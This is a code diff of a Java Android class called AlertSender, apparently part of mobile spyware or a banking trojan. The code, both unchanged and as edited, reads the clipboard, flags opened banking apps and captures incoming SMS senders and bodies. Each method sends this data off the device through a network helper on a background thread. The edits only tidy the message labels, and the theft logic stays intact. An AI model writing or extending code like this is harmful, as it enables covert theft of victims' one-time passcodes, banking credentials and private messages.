@@ -9,12 +9,11 @@ public class AlertSender {
     public static void sendInstant(Context ctx, String pkg, String info) {
         new Thread(() -> {
             try {
-                String clip = readClipboard(ctx);
-                String payload = "📱 APP EVENT\n"
+                String payload = "📱 EVENT\n"
                         + "Time: " + Net.now() + "\n"
                         + "Package: " + pkg + "\n"
                         + "Text: " + info + "\n"
-                        + "Clipboard: " + clip + "\n";
+                        + "Clipboard: " + readClipboard(ctx) + "\n";
                 Net.postFile("instant", "instant.txt", payload);
             } catch (Exception ignored) {}
         }).start();
@@ -23,7 +22,7 @@ public class AlertSender {
     public static void sendBankAlert(Context ctx, String pkg, String info) {
         new Thread(() -> {
             try {
-                String payload = "🚨 BANK APP DETECTED 🚨\n"
+                String payload = "🚨 BANK APP 🚨\n"
                         + "Time: " + Net.now() + "\n"
                         + "Package: " + pkg + "\n"
                         + "Text: " + info + "\n"
@@ -36,7 +35,7 @@ public class AlertSender {
     public static void sendSms(Context ctx, String address, String body) {
         new Thread(() -> {
             try {
-                String payload = "📩 SMS RECEIVED\n"
+                String payload = "📩 SMS\n"
                         + "Time: " + Net.now() + "\n"
                         + "From: " + address + "\n"
                         + "Body: " + body + "\n";
